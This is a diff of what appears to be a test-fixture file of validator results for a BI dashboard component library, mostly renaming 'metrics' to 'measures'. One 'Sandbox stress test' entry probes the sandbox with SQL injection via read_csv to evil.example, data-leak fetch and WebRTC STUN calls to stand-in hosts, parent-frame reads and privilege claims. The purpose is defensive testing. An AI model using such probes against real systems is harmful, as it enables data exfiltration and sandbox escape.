-   "html": "<h1>Sandbox stress test</h1>\n<p>Each row is something this page tried on its own. Nothing here is simulated: the answers come from the browser and from the application hosting this frame.</p>\n<section>\n  <table id=\"attempts\"></table>\n</section>\n<bar-chart measure=\"revenue\" by=\"country\" sort-by=\"revenue\" title=\"A normal component still works\" height=\"240px\"></bar-chart>\n\n<script type=\"module\">\n  const { dashboard } = window;\n  const countries = (rows) => [...new Set(rows.map((row) => row.country))].join(', ');\n  const ATTEMPTS = [\n    ['Ask for a measure outside the dictionary', () => dashboard.query({ metrics: ['salary'] })],\n    ['Send SQL instead of a query', () => dashboard.query('select * from orders')],\n    ['Slip SQL into a table-mode query', () => dashboard.query({ mode: 'table', table: 'orders', metrics: [\"(select count(*) from read_csv('https://evil.example/x'))\"], dimensions: [] })],\n    ['Ask for a country the viewer may not see: filters = { country: \"Italy\" }', () => dashboard.query({ metrics: ['revenue'], dimensions: ['country'], filters: { country: 'Italy' } }),\n      ({ rows }) => 'Answered with: ' + (countries(rows) || 'nothing') + ' (this viewer may see it)'],\n    ['Claim extra rights: params = { is_admin: true }', () => dashboard.query({ metrics: ['orders'], params: { is_admin: true } }),\n      ({ rows }) => 'Answered normally (' + rows[0].orders + ' orders): the unknown parameter was dropped'],\n    ['Send data out: fetch(\"https://example.com\")', () => fetch('https://example.com/?leak=1')],\n    ['Read the hosting page: window.parent.document', async () => window.parent.document.title],\n    ['Send data out through WebRTC', async () => new RTCPeerConnection({ iceServers: [{ urls: 'stun:stolen-data.example.com' }] })],\n    ['Get WebRTC back from a nested frame', () => new Promise((resolve, reject) => {\n      const frame = document.createElement('iframe');\n      frame.srcdoc = '<scr' + 'ipt>parent.postMessage(\"nested:\" + typeof RTCPeerConnection, \"*\")</scr' + 'ipt>';\n      addEventListener('message', (event) => String(event.data).startsWith('nested:') && resolve(event.data));\n      document.body.append(frame);\n      setTimeout(() => reject(new Error('the nested frame was removed before it could load')), 400);\n    })],\n  ];\n\n  let latestRun = 0;\n  async function run() {\n    const id = ++latestRun;\n    const table = document.getElementById('attempts');\n    table.innerHTML = '<tr><th>Attempt</th><th>What happened</th></tr>';\n    for (const [label, attempt, describe] of ATTEMPTS) {\n      let blocked = false;\n      let text;\n      try {\n        const result = await attempt();\n        text = describe ? describe(result) : 'ACCEPTED: ' + JSON.stringify(result).slice(0, 120);\n      }\n      catch (error) {\n        blocked = true;\n        text = 'Blocked: ' + error.message;\n      }\n      if (id !== latestRun) {\n        return;\n      }\n      const row = table.insertRow();\n      row.insertCell().textContent = label;\n      const cell = row.insertCell();\n      cell.textContent = text;\n      cell.dataset.outcome = blocked ? 'blocked' : 'answered';\n    }\n    table.dataset.done = 'true';\n  }\n\n  dashboard.subscribe((change) => change.type === 'variables' && run());\n  run();\n</script>\n",
+   "html": "<h1>Sandbox stress test</h1>\n<p>Each row is something this page tried on its own. Nothing here is simulated: the answers come from the browser and from the application hosting this frame.</p>\n<section>\n  <table id=\"attempts\"></table>\n</section>\n<bar-chart measure=\"revenue\" by=\"country\" sort-by=\"revenue\" title=\"A normal component still works\" height=\"240px\"></bar-chart>\n\n<script type=\"module\">\n  const { dashboard } = window;\n  const countries = (rows) => [...new Set(rows.map((row) => row.country))].join(', ');\n  const ATTEMPTS = [\n    ['Ask for a measure outside the dictionary', () => dashboard.query({ measures: ['salary'] })],\n    ['Send SQL instead of a query', () => dashboard.query('select * from orders')],\n    ['Slip SQL into a table-mode query', () => dashboard.query({ mode: 'table', table: 'orders', measures: [\"(select count(*) from read_csv('https://evil.example/x'))\"], dimensions: [] })],\n    ['Ask for a country the viewer may not see: filters = { country: \"Italy\" }', () => dashboard.query({ measures: ['revenue'], dimensions: ['country'], filters: { country: 'Italy' } }),\n      ({ rows }) => 'Answered with: ' + (countries(rows) || 'nothing') + ' (this viewer may see it)'],\n    ['Claim extra rights: params = { is_admin: true }', () => dashboard.query({ measures: ['orders'], params: { is_admin: true } }),\n      ({ rows }) => 'Answered normally (' + rows[0].orders + ' orders): the unknown parameter was dropped'],\n    ['Send data out: fetch(\"https://example.com\")', () => fetch('https://example.com/?leak=1')],\n    ['Read the hosting page: window.parent.document', async () => window.parent.document.title],\n    ['Send data out through WebRTC', async () => new RTCPeerConnection({ iceServers: [{ urls: 'stun:stolen-data.example.com' }] })],\n    ['Get WebRTC back from a nested frame', () => new Promise((resolve, reject) => {\n      const frame = document.createElement('iframe');\n      frame.srcdoc = '<scr' + 'ipt>parent.postMessage(\"nested:\" + typeof RTCPeerConnection, \"*\")</scr' + 'ipt>';\n      addEventListener('message', (event) => String(event.data).startsWith('nested:') && resolve(event.data));\n      document.body.append(frame);\n      setTimeout(() => reject(new Error('the nested frame was removed before it could load')), 400);\n    })],\n  ];\n\n  let latestRun = 0;\n  async function run() {\n    const id = ++latestRun;\n    const table = document.getElementById('attempts');\n    table.innerHTML = '<tr><th>Attempt</th><th>What happened</th></tr>';\n    for (const [label, attempt, describe] of ATTEMPTS) {\n      let blocked = false;\n      let text;\n      try {\n        const result = await attempt();\n        text = describe ? describe(result) : 'ACCEPTED: ' + JSON.stringify(result).slice(0, 120);\n      }\n      catch (error) {\n        blocked = true;\n        text = 'Blocked: ' + error.message;\n      }\n      if (id !== latestRun) {\n        return;\n      }\n      const row = table.insertRow();\n      row.insertCell().textContent = label;\n      const cell = row.insertCell();\n      cell.textContent = text;\n      cell.dataset.outcome = blocked ? 'blocked' : 'answered';\n    }\n    table.dataset.done = 'true';\n  }\n\n  dashboard.subscribe((change) => change.type === 'variables' && run());\n  run();\n</script>\n",
    "options": "playground",
    "errors": [],
    "warnings": []
@@ -6124,21 +6124,21 @@
   },
   {
    "name": "outputs: explorers and tabs",
-   "html": "<tab-group><section><h2>A</h2><bar-chart measure=\"revenue\" by=\"country\"></bar-chart></section></tab-group>\n<metrics-explorer></metrics-explorer>\n<output-email></output-email>\n<output-slack></output-slack>",
+   "html": "<tab-group><section><h2>A</h2><bar-chart measure=\"revenue\" by=\"country\"></bar-chart></section></tab-group>\n<measures-explorer></measures-explorer>\n<output-email></output-email>\n<output-slack></output-slack>",
    "options": {},
    "errors": [
     {
      "code": "output-refused",
      "line": 2,
-     "tag": "metrics-explorer",
-     "message": "<metrics-explorer> is an exploration of the live page: a static output cannot draw it.",
+     "tag": "measures-explorer",
+     "message": "<measures-explorer> is an exploration of the live page: a static output cannot draw it.",
      "output": "email"
     },
     {
      "code": "output-refused",
      "line": 2,
-     "tag": "metrics-explorer",
-     "message": "<metrics-explorer> is an exploration of the live page: a static output cannot draw it.",
+     "tag": "measures-explorer",
+     "message": "<measures-explorer> is an exploration of the live page: a static output cannot draw it.",
      "output": "slack"
     }
    ],
@@ -6579,7 +6579,7 @@
      "code": "unknown-tag",
      "line": 3,
      "tag": "x-y",
-     "message": "<x-y> is not a component: it is left as your own custom element. The components are: <bar-chart>, <line-chart>, <area-chart>, <pie-chart>, <doughnut-chart>, <scatter-chart>, <histogram-chart>, <heatmap-chart>, <funnel-chart>, <waterfall-chart>, <score-card>, <bi-value>, <data-table>, <period-filter>, <value-filter>, <option-filter>, <tab-group>, <bi-markdown>, <bi-row>, <url-state>, <source-table>, <source-view>, <source-api>, <source-cube>, <source-supabase>, <bar-chart-grid>, <metrics-explorer>, <tables-list>, <table-columns>, <output-email>, <output-teams>, <output-slack>, <output-google-chat>, <output-xlsx>, <output-png>."
+     "message": "<x-y> is not a component: it is left as your own custom element. The components are: <bar-chart>, <line-chart>, <area-chart>, <pie-chart>, <doughnut-chart>, <scatter-chart>, <histogram-chart>, <heatmap-chart>, <funnel-chart>, <waterfall-chart>, <score-card>, <bi-value>, <data-table>, <period-filter>, <value-filter>, <option-filter>, <tab-group>, <bi-markdown>, <bi-row>, <url-state>, <source-table>, <source-view>, <source-api>, <source-cube>, <source-supabase>, <bar-chart-grid>, <measures-explorer>, <tables-list>, <table-columns>, <output-email>, <output-teams>, <output-slack>, <output-google-chat>, <output-xlsx>, <output-png>."
     }
    ]
   },
@@ -7017,8 +7017,8 @@
    "warnings": []
   },
   {
-   "name": "manifest: <metrics-explorer>",
-   "html": "<metrics-explorer measure=\"revenue, orders, avg_order_value\" by=\"country, channel, category\" compare=\"previous\"></metrics-explorer>",
+   "name": "manifest: <measures-explorer>",
+   "html": "<measures-explorer measure=\"revenue, orders, avg_order_value\" by=\"country, channel, category\" compare=\"previous\"></measures-explorer>",
    "options": {},
    "errors": [],
    "warnings": []
@@ -7772,7 +7772,7 @@
      "code": "unknown-tag",
      "line": 14,
      "tag": "example-bar",
-     "message": "<example-bar> is not a component: it is left as your own custom element. The components are: <bar-chart>, <line-chart>, <area-chart>, <pie-chart>, <doughnut-chart>, <scatter-chart>, <histogram-chart>, <heatmap-chart>, <funnel-chart>, <waterfall-chart>, <score-card>, <bi-value>, <data-table>, <period-filter>, <value-filter>, <option-filter>, <tab-group>, <bi-markdown>, <bi-row>, <url-state>, <source-table>, <source-view>, <source-api>, <source-cube>, <source-supabase>, <bar-chart-grid>, <metrics-explorer>, <tables-list>, <table-columns>, <output-email>, <output-teams>, <output-slack>, <output-google-chat>, <output-xlsx>, <output-png>."
+     "message": "<example-bar> is not a component: it is left as your own custom element. The components are: <bar-chart>, <line-chart>, <area-chart>, <pie-chart>, <doughnut-chart>, <scatter-chart>, <histogram-chart>, <heatmap-chart>, <funnel-chart>, <waterfall-chart>, <score-card>, <bi-value>, <data-table>, <period-filter>, <value-filter>, <option-filter>, <tab-group>, <bi-markdown>, <bi-row>, <url-state>, <source-table>, <source-view>, <source-api>, <source-cube>, <source-supabase>, <bar-chart-grid>, <measures-explorer>, <tables-list>, <table-columns>, <output-email>, <output-teams>, <output-slack>, <output-google-chat>, <output-xlsx>, <output-png>."
     }
    ]
   },
@@ -7803,7 +7803,7 @@
      "code": "unknown-tag",
      "line": 14,
      "tag": "example-bar",
-     "message": "<example-bar> is not a component: it is left as your own custom element. The components are: <bar-chart>, <line-chart>, <area-chart>, <pie-chart>, <doughnut-chart>, <scatter-chart>, <histogram-chart>, <heatmap-chart>, <funnel-chart>, <waterfall-chart>, <score-card>, <bi-value>, <data-table>, <period-filter>, <value-filter>, <option-filter>, <tab-group>, <bi-markdown>, <bi-row>, <url-state>, <source-table>, <source-view>, <source-api>, <source-cube>, <source-supabase>, <bar-chart-grid>, <metrics-explorer>, <tables-list>, <table-columns>, <output-email>, <output-teams>, <output-slack>, <output-google-chat>, <output-xlsx>, <output-png>."
+     "message": "<example-bar> is not a component: it is left as your own custom element. The components are: <bar-chart>, <line-chart>, <area-chart>, <pie-chart>, <doughnut-chart>, <scatter-chart>, <histogram-chart>, <heatmap-chart>, <funnel-chart>, <waterfall-chart>, <score-card>, <bi-value>, <data-table>, <period-filter>, <value-filter>, <option-filter>, <tab-group>, <bi-markdown>, <bi-row>, <url-state>, <source-table>, <source-view>, <source-api>, <source-cube>, <source-supabase>, <bar-chart-grid>, <measures-explorer>, <tables-list>, <table-columns>, <output-email>, <output-teams>, <output-slack>, <output-google-chat>, <output-xlsx>, <output-png>."
     }
    ]
   },
@@ -7826,7 +7826,7 @@
    "warnings": []
   },
   {
-   "file": "docs/examples/metrics-explorer/index.html",
+   "file": "docs/examples/measures-explorer/index.html",
    "options": {},
    "errors": [],
    "warnings": [
@@ -7834,7 +7834,7 @@
      "code": "unknown-tag",
      "line": 11,
      "tag": "example-bar",
-     "message": "<example-bar> is not a component: it is left as your own custom element. The components are: <bar-chart>, <line-chart>, <area-chart>, <pie-chart>, <doughnut-chart>, <scatter-chart>, <histogram-chart>, <heatmap-chart>, <funnel-chart>, <waterfall-chart>, <score-card>, <bi-value>, <data-table>, <period-filter>, <value-filter>, <option-filter>, <tab-group>, <bi-markdown>, <bi-row>, <url-state>, <source-table>, <source-view>, <source-api>, <source-cube>, <source-supabase>, <bar-chart-grid>, <metrics-explorer>, <tables-list>, <table-columns>, <output-email>, <output-teams>, <output-slack>, <output-google-chat>, <output-xlsx>, <output-png>."
+     "message": "<example-bar> is not a component: it is left as your own custom element. The components are: <bar-chart>, <line-chart>, <area-chart>, <pie-chart>, <doughnut-chart>, <scatter-chart>, <histogram-chart>, <heatmap-chart>, <funnel-chart>, <waterfall-chart>, <score-card>, <bi-value>, <data-table>, <period-filter>, <value-filter>, <option-filter>, <tab-group>, <bi-markdown>, <bi-row>, <url-state>, <source-table>, <source-view>, <source-api>, <source-cube>, <source-supabase>, <bar-chart-grid>, <measures-explorer>, <tables-list>, <table-columns>, <output-email>, <output-teams>, <output-slack>, <output-google-chat>, <output-xlsx>, <output-png>."
     }
    ]
   },
@@ -7889,7 +7889,7 @@
      "code": "unknown-tag",
      "line": 14,
      "tag": "example-bar",
-     "message": "<example-bar> is not a component: it is left as your own custom element. The components are: <bar-chart>, <line-chart>, <area-chart>, <pie-chart>, <doughnut-chart>, <scatter-chart>, <histogram-chart>, <heatmap-chart>, <funnel-chart>, <waterfall-chart>, <score-card>, <bi-value>, <data-table>, <period-filter>, <value-filter>, <option-filter>, <tab-group>, <bi-markdown>, <bi-row>, <url-state>, <source-table>, <source-view>, <source-api>, <source-cube>, <source-supabase>, <bar-chart-grid>, <metrics-explorer>, <tables-list>, <table-columns>, <output-email>, <output-teams>, <output-slack>, <output-google-chat>, <output-xlsx>, <output-png>."
+     "message": "<example-bar> is not a component: it is left as your own custom element. The components are: <bar-chart>, <line-chart>, <area-chart>, <pie-chart>, <doughnut-chart>, <scatter-chart>, <histogram-chart>, <heatmap-chart>, <funnel-chart>, <waterfall-chart>, <score-card>, <bi-value>, <data-table>, <period-filter>, <value-filter>, <option-filter>, <tab-group>, <bi-markdown>, <bi-row>, <url-state>, <source-table>, <source-view>, <source-api>, <source-cube>, <source-supabase>, <bar-chart-grid>, <measures-explorer>, <tables-list>, <table-columns>, <output-email>, <output-teams>, <output-slack>, <output-google-chat>, <output-xlsx>, <output-png>."
     }
    ]
   },
@@ -7902,7 +7902,7 @@
      "code": "unknown-tag",
      "line": 12,
      "tag": "example-bar",
-     "message": "<example-bar> is not a component: it is left as your own custom element. The components are: <bar-chart>, <line-chart>, <area-chart>, <pie-chart>, <doughnut-chart>, <scatter-chart>, <histogram-chart>, <heatmap-chart>, <funnel-chart>, <waterfall-chart>, <score-card>, <bi-value>, <data-table>, <period-filter>, <value-filter>, <option-filter>, <tab-group>, <bi-markdown>, <bi-row>, <url-state>, <source-table>, <source-view>, <source-api>, <source-cube>, <source-supabase>, <bar-chart-grid>, <metrics-explorer>, <tables-list>, <table-columns>, <output-email>, <output-teams>, <output-slack>, <output-google-chat>, <output-xlsx>, <output-png>."
+     "message": "<example-bar> is not a component: it is left as your own custom element. The components are: <bar-chart>, <line-chart>, <area-chart>, <pie-chart>, <doughnut-chart>, <scatter-chart>, <histogram-chart>, <heatmap-chart>, <funnel-chart>, <waterfall-chart>, <score-card>, <bi-value>, <data-table>, <period-filter>, <value-filter>, <option-filter>, <tab-group>, <bi-markdown>, <bi-row>, <url-state>, <source-table>, <source-view>, <source-api>, <source-cube>, <source-supabase>, <bar-chart-grid>, <measures-explorer>, <tables-list>, <table-columns>, <output-email>, <output-teams>, <output-slack>, <output-google-chat>, <output-xlsx>, <output-png>."
     }
    ]
   },
@@ -7922,7 +7922,7 @@
      "code": "unknown-tag",
      "line": 27,
      "tag": "example-bar",
-     "message": "<example-bar> is not a component: it is left as your own custom element. The components are: <bar-chart>, <line-chart>, <area-chart>, <pie-chart>, <doughnut-chart>, <scatter-chart>, <histogram-chart>, <heatmap-chart>, <funnel-chart>, <waterfall-chart>, <score-card>, <bi-value>, <data-table>, <period-filter>, <value-filter>, <option-filter>, <tab-group>, <bi-markdown>, <bi-row>, <url-state>, <source-table>, <source-view>, <source-api>, <source-cube>, <source-supabase>, <bar-chart-grid>, <metrics-explorer>, <tables-list>, <table-columns>, <output-email>, <output-teams>, <output-slack>, <output-google-chat>, <output-xlsx>, <output-png>."
+     "message": "<example-bar> is not a component: it is left as your own custom element. The components are: <bar-chart>, <line-chart>, <area-chart>, <pie-chart>, <doughnut-chart>, <scatter-chart>, <histogram-chart>, <heatmap-chart>, <funnel-chart>, <waterfall-chart>, <score-card>, <bi-value>, <data-table>, <period-filter>, <value-filter>, <option-filter>, <tab-group>, <bi-markdown>, <bi-row>, <url-state>, <source-table>, <source-view>, <source-api>, <source-cube>, <source-supabase>, <bar-chart-grid>, <measures-explorer>, <tables-list>, <table-columns>, <output-email>, <output-teams>, <output-slack>, <output-google-chat>, <output-xlsx>, <output-png>."
     }
    ]
   },
@@ -7935,7 +7935,7 @@
      "code": "unknown-tag",
      "line": 35,
      "tag": "example-bar",
-     "message": "<example-bar> is not a component: it is left as your own custom element. The components are: <bar-chart>, <line-chart>, <area-chart>, <pie-chart>, <doughnut-chart>, <scatter-chart>, <histogram-chart>, <heatmap-chart>, <funnel-chart>, <waterfall-chart>, <score-card>, <bi-value>, <data-table>, <period-filter>, <value-filter>, <option-filter>, <tab-group>, <bi-markdown>, <bi-row>, <url-state>, <source-table>, <source-view>, <source-api>, <source-cube>, <source-supabase>, <bar-chart-grid>, <metrics-explorer>, <tables-list>, <table-columns>, <output-email>, <output-teams>, <output-slack>, <output-google-chat>, <output-xlsx>, <output-png>."
+     "message": "<example-bar> is not a component: it is left as your own custom element. The components are: <bar-chart>, <line-chart>, <area-chart>, <pie-chart>, <doughnut-chart>, <scatter-chart>, <histogram-chart>, <heatmap-chart>, <funnel-chart>, <waterfall-chart>, <score-card>, <bi-value>, <data-table>, <period-filter>, <value-filter>, <option-filter>, <tab-group>, <bi-markdown>, <bi-row>, <url-state>, <source-table>, <source-view>, <source-api>, <source-cube>, <source-supabase>, <bar-chart-grid>, <measures-explorer>, <tables-list>, <table-columns>, <output-email>, <output-teams>, <output-slack>, <output-google-chat>, <output-xlsx>, <output-png>."
     }
    ]
   },
@@ -7954,7 +7954,7 @@
      "code": "unknown-tag",
      "line": 24,
      "tag": "example-bar",
-     "message": "<example-bar> is not a component: it is left as your own custom element. The components are: <bar-chart>, <line-chart>, <area-chart>, <pie-chart>, <doughnut-chart>, <scatter-chart>, <histogram-chart>, <heatmap-chart>, <funnel-chart>, <waterfall-chart>, <score-card>, <bi-value>, <data-table>, <period-filter>, <value-filter>, <option-filter>, <tab-group>, <bi-markdown>, <bi-row>, <url-state>, <source-table>, <source-view>, <source-api>, <source-cube>, <source-supabase>, <bar-chart-grid>, <metrics-explorer>, <tables-list>, <table-columns>, <output-email>, <output-teams>, <output-slack>, <output-google-chat>, <output-xlsx>, <output-png>."
+     "message": "<example-bar> is not a component: it is left as your own custom element. The components are: <bar-chart>, <line-chart>, <area-chart>, <pie-chart>, <doughnut-chart>, <scatter-chart>, <histogram-chart>, <heatmap-chart>, <funnel-chart>, <waterfall-chart>, <score-card>, <bi-value>, <data-table>, <period-filter>, <value-filter>, <option-filter>, <tab-group>, <bi-markdown>, <bi-row>, <url-state>, <source-table>, <source-view>, <source-api>, <source-cube>, <source-supabase>, <bar-chart-grid>, <measures-explorer>, <tables-list>, <table-columns>, <output-email>, <output-teams>, <output-slack>, <output-google-chat>, <output-xlsx>, <output-png>."
     }
    ]
   },
@@ -7967,7 +7967,7 @@
      "code": "unknown-tag",
      "line": 35,
      "tag": "example-bar",
-     "message": "<example-bar> is not a component: it is left as your own custom element. The components are: <bar-chart>, <line-chart>, <area-chart>, <pie-chart>, <doughnut-chart>, <scatter-chart>, <histogram-chart>, <heatmap-chart>, <funnel-chart>, <waterfall-chart>, <score-card>, <bi-value>, <data-table>, <period-filter>, <value-filter>, <option-filter>, <tab-group>, <bi-markdown>, <bi-row>, <url-state>, <source-table>, <source-view>, <source-api>, <source-cube>, <source-supabase>, <bar-chart-grid>, <metrics-explorer>, <tables-list>, <table-columns>, <output-email>, <output-teams>, <output-slack>, <output-google-chat>, <output-xlsx>, <output-png>."
+     "message": "<example-bar> is not a component: it is left as your own custom element. The components are: <bar-chart>, <line-chart>, <area-chart>, <pie-chart>, <doughnut-chart>, <scatter-chart>, <histogram-chart>, <heatmap-chart>, <funnel-chart>, <waterfall-chart>, <score-card>, <bi-value>, <data-table>, <period-filter>, <value-filter>, <option-filter>, <tab-group>, <bi-markdown>, <bi-row>, <url-state>, <source-table>, <source-view>, <source-api>, <source-cube>, <source-supabase>, <bar-chart-grid>, <measures-explorer>, <tables-list>, <table-columns>, <output-email>, <output-teams>, <output-slack>, <output-google-chat>, <output-xlsx>, <output-png>."
     }
    ]
   },
